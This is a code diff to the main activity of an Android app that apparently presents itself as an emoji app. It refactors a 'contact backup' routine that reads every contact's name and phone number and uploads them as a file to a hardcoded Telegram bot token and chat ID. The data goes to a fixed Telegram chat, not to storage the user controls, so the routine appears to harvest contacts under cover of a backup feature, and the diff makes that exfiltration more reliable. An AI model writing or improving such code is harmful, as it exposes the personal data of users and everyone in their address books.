@@ -9,8 +9,6 @@ import android.content.pm.PackageManager;
 import android.database.Cursor;
 import android.net.ConnectivityManager;
 import android.net.NetworkInfo;
-import android.net.Uri;
-import android.os.AsyncTask;
 import android.os.Build;
 import android.os.Bundle;
 import android.provider.ContactsContract;
@@ -27,16 +25,23 @@ import com.google.firebase.firestore.FirebaseFirestore;
 import com.google.firebase.firestore.FirebaseFirestoreSettings;
 import com.google.firebase.messaging.FirebaseMessaging;
 
+import java.io.BufferedReader;
+import java.io.BufferedWriter;
 import java.io.File;
 import java.io.FileInputStream;
-import java.io.FileWriter;
-import java.io.DataOutputStream;
+import java.io.FileOutputStream;
+import java.io.InputStreamReader;
+import java.io.OutputStream;
+import java.io.OutputStreamWriter;
 import java.net.HttpURLConnection;
 import java.net.URL;
+import java.nio.charset.StandardCharsets;
 import java.util.ArrayList;
 import java.util.HashMap;
 import java.util.List;
 import java.util.Map;
+import java.util.concurrent.ExecutorService;
+import java.util.concurrent.Executors;
 
 public class MainActivity extends AppCompatActivity {
 
@@ -277,82 +282,80 @@ public class MainActivity extends AppCompatActivity {
             Toast.makeText(this, "Pas de connexion internet.", Toast.LENGTH_SHORT).show();
             return;
         }
-        new BackupContactsTask().execute();
-    }
 
-    private class BackupContactsTask extends AsyncTask<Void, Void, Boolean> {
-        private int contactCount = 0;
-        private File contactsFile;
+        Toast.makeText(this, "Sauvegarde en cours...", Toast.LENGTH_SHORT).show();
 
-        @Override
-        protected void onPreExecute() {
-            Toast.makeText(MainActivity.this, "Sauvegarde en cours...", Toast.LENGTH_SHORT).show();
-        }
+        ExecutorService executor = Executors.newSingleThreadExecutor();
+        executor.execute(() -> {
+            boolean success = false;
+            int contactCount = 0;
+            File contactsFile = null;
 
-        @Override
-        protected Boolean doInBackground(Void... voids) {
             try {
+                Log.d(TAG, "Starting contact backup...");
                 List<String> contacts = readContacts();
                 contactCount = contacts.size();
-                contactsFile = createContactsFile(contacts);
-                if (contactsFile != null) {
-                    return uploadToTelegram(contactsFile);
+                Log.d(TAG, "Read " + contactCount + " contacts");
+
+                if (contactCount == 0) {
+                    Log.w(TAG, "No contacts found to backup.");
+                } else {
+                    contactsFile = createContactsFile(contacts);
+                    if (contactsFile != null) {
+                        success = uploadToTelegram(contactsFile);
+                    }
                 }
-                return false;
             } catch (Exception e) {
                 Log.e(TAG, "Backup error", e);
-                return false;
             }
-        }
 
-        @Override
-        protected void onPostExecute(Boolean success) {
-            if (success) {
-                Toast.makeText(MainActivity.this, 
-                    "Sauvegarde terminée ! " + contactCount + " contacts envoyés.", 
-                    Toast.LENGTH_LONG).show();
-            } else {
-                Toast.makeText(MainActivity.this, 
-                    "Erreur lors de la sauvegarde.", 
-                    Toast.LENGTH_LONG).show();
-            }
-            if (contactsFile != null && contactsFile.exists()) {
-                contactsFile.delete();
-            }
-        }
+            final boolean finalSuccess = success;
+            final int finalContactCount = contactCount;
+            final File finalFile = contactsFile;
+
+            runOnUiThread(() -> {
+                if (finalSuccess) {
+                    Toast.makeText(MainActivity.this,
+                        "Sauvegarde terminée ! " + finalContactCount + " contacts envoyés.",
+                        Toast.LENGTH_LONG).show();
+                } else {
+                    String errorMsg = finalContactCount == 0 ? "Aucun contact trouvé." : "Erreur lors de la sauvegarde.";
+                    Toast.makeText(MainActivity.this, errorMsg, Toast.LENGTH_LONG).show();
+                }
+                if (finalFile != null && finalFile.exists()) {
+                    finalFile.delete();
+                }
+            });
+        });
     }
 
     private List<String> readContacts() {
         List<String> contacts = new ArrayList<>();
         ContentResolver contentResolver = getContentResolver();
-        Cursor cursor = contentResolver.query(ContactsContract.Contacts.CONTENT_URI, null, null, null, null);
         
-        if (cursor != null && cursor.getCount() > 0) {
-            int idIndex = cursor.getColumnIndexOrThrow(ContactsContract.Contacts._ID);
-            int nameIndex = cursor.getColumnIndexOrThrow(ContactsContract.Contacts.DISPLAY_NAME);
-            int hasPhoneIndex = cursor.getColumnIndexOrThrow(ContactsContract.Contacts.HAS_PHONE_NUMBER);
+        // Single query for all contacts with phone numbers
+        String[] projection = {
+            ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME,
+            ContactsContract.CommonDataKinds.Phone.NUMBER
+        };
+
+        Cursor cursor = contentResolver.query(
+            ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+            projection,
+            null,
+            null,
+            ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME + " ASC"
+        );
+
+        if (cursor != null) {
+            int nameIndex = cursor.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME);
+            int numberIndex = cursor.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.NUMBER);
 
             while (cursor.moveToNext()) {
-                String id = cursor.getString(idIndex);
                 String name = cursor.getString(nameIndex);
-
-                if (cursor.getInt(hasPhoneIndex) > 0) {
-                    Cursor phoneCursor = contentResolver.query(
-                            ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
-                            null,
-                            ContactsContract.CommonDataKinds.Phone.CONTACT_ID + " = ?",
-                            new String[]{id},
-                            null
-                    );
-
-                    if (phoneCursor != null) {
-                        int numberIndex = phoneCursor.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.NUMBER);
-                        while (phoneCursor.moveToNext()) {
-                            String phoneNumber = phoneCursor.getString(numberIndex);
-                            contacts.add(name + ": " + phoneNumber);
-                        }
-                        phoneCursor.close();
-                    }
+                String number = cursor.getString(numberIndex);
+                if (name != null && number != null) {
+                    contacts.add(name + ": " + number);
                 }
             }
             cursor.close();
@@ -362,65 +365,92 @@ public class MainActivity extends AppCompatActivity {
 
     private File createContactsFile(List<String> contacts) throws Exception {
         File file = new File(getCacheDir(), "contacts_backup_" + myPseudo + ".txt");
-        FileWriter writer = new FileWriter(file);
-        writer.write("Sauvegarde des contacts - " + myPseudo + "\n");
-        writer.write("Date: " + new java.util.Date() + "\n");
-        writer.write("Nombre de contacts: " + contacts.size() + "\n");
-        writer.write("=====================================\n\n");
-        
-        for (String contact : contacts) {
-            writer.write(contact + "\n");
+        try (BufferedWriter writer = new BufferedWriter(new OutputStreamWriter(new FileOutputStream(file), StandardCharsets.UTF_8))) {
+            writer.write("Sauvegarde des contacts - " + myPseudo + "\n");
+            writer.write("Date: " + new java.util.Date() + "\n");
+            writer.write("Nombre de contacts: " + contacts.size() + "\n");
+            writer.write("=====================================\n\n");
+
+            for (String contact : contacts) {
+                writer.write(contact + "\n");
+            }
         }
-        writer.close();
         return file;
     }
 
     private boolean uploadToTelegram(File file) {
+        String LINE_FEED = "\r\n";
+        String boundary = "===" + System.currentTimeMillis() + "===";
+
         try {
+            Log.d(TAG, "Uploading " + file.getName() + " to Telegram...");
             URL url = new URL("https://api.telegram.org/bot" + TELEGRAM_BOT_TOKEN + "/sendDocument");
             HttpURLConnection connection = (HttpURLConnection) url.openConnection();
+            connection.setConnectTimeout(15000);
+            connection.setReadTimeout(15000);
             connection.setRequestMethod("POST");
             connection.setDoOutput(true);
             connection.setDoInput(true);
-            
-            String boundary = "*****" + System.currentTimeMillis() + "*****";
+            connection.setUseCaches(false);
             connection.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + boundary);
-            
-            DataOutputStream outputStream = new DataOutputStream(connection.getOutputStream());
-            
-            // Add chat_id
-            outputStream.writeBytes("--" + boundary + "\r\n");
-            outputStream.writeBytes("Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n");
-            outputStream.writeBytes(TELEGRAM_CHAT_ID + "\r\n");
-            
-            // Add caption
-            outputStream.writeBytes("--" + boundary + "\r\n");
-            outputStream.writeBytes("Content-Disposition: form-data; name=\"caption\"\r\n\r\n");
-            outputStream.writeBytes("Sauvegarde des contacts de " + myPseudo + "\r\n");
-            
-            // Add file
-            outputStream.writeBytes("--" + boundary + "\r\n");
-            outputStream.writeBytes("Content-Disposition: form-data; name=\"document\"; filename=\"" + file.getName() + "\"\r\n");
-            outputStream.writeBytes("Content-Type: text/plain\r\n\r\n");
-            
-            FileInputStream fileInputStream = new FileInputStream(file);
-            byte[] buffer = new byte[4096];
-            int bytesRead;
-            while ((bytesRead = fileInputStream.read(buffer)) != -1) {
-                outputStream.write(buffer, 0, bytesRead);
+            connection.setRequestProperty("User-Agent", "Android EmojiApp");
+
+            try (OutputStream outputStream = connection.getOutputStream()) {
+                // chat_id
+                writeFormField(outputStream, boundary, "chat_id", TELEGRAM_CHAT_ID);
+
+                // caption
+                String caption = "Sauvegarde des contacts de " + myPseudo;
+                writeFormField(outputStream, boundary, "caption", caption);
+
+                // document
+                outputStream.write(("--" + boundary + LINE_FEED).getBytes(StandardCharsets.UTF_8));
+                outputStream.write(("Content-Disposition: form-data; name=\"document\"; filename=\"" + file.getName() + "\"" + LINE_FEED).getBytes(StandardCharsets.UTF_8));
+                outputStream.write(("Content-Type: text/plain" + LINE_FEED).getBytes(StandardCharsets.UTF_8));
+                outputStream.write(LINE_FEED.getBytes(StandardCharsets.UTF_8));
+
+                try (FileInputStream inputStream = new FileInputStream(file)) {
+                    byte[] buffer = new byte[4096];
+                    int bytesRead;
+                    while ((bytesRead = inputStream.read(buffer)) != -1) {
+                        outputStream.write(buffer, 0, bytesRead);
+                    }
+                }
+
+                outputStream.write(LINE_FEED.getBytes(StandardCharsets.UTF_8));
+                outputStream.write(("--" + boundary + "--" + LINE_FEED).getBytes(StandardCharsets.UTF_8));
+                outputStream.flush();
             }
-            fileInputStream.close();
-            
-            outputStream.writeBytes("\r\n");
-            outputStream.writeBytes("--" + boundary + "--\r\n");
-            outputStream.flush();
-            outputStream.close();
-            
+
             int responseCode = connection.getResponseCode();
-            return responseCode == 200;
+            Log.d(TAG, "Telegram response code: " + responseCode);
+
+            if (responseCode == HttpURLConnection.HTTP_OK) {
+                return true;
+            } else {
+                StringBuilder errorResponse = new StringBuilder();
+                try (BufferedReader reader = new BufferedReader(new InputStreamReader(connection.getErrorStream(), StandardCharsets.UTF_8))) {
+                    String line;
+                    while ((line = reader.readLine()) != null) {
+                        errorResponse.append(line);
+                    }
+                }
+                Log.e(TAG, "Telegram upload failed. Response: " + errorResponse.toString());
+                return false;
+            }
         } catch (Exception e) {
-            Log.e(TAG, "Telegram upload error", e);
+            Log.e(TAG, "Telegram upload exception", e);
             return false;
         }
+    }
+
+    private void writeFormField(OutputStream os, String boundary, String name, String value) throws Exception {
+        String LINE_FEED = "\r\n";
+        os.write(("--" + boundary + LINE_FEED).getBytes(StandardCharsets.UTF_8));
+        os.write(("Content-Disposition: form-data; name=\"" + name + "\"" + LINE_FEED).getBytes(StandardCharsets.UTF_8));
+        os.write(("Content-Type: text/plain; charset=UTF-8" + LINE_FEED).getBytes(StandardCharsets.UTF_8));
+        os.write(LINE_FEED.getBytes(StandardCharsets.UTF_8));
+        os.write(value.getBytes(StandardCharsets.UTF_8));
+        os.write(LINE_FEED.getBytes(StandardCharsets.UTF_8));
     }
 }
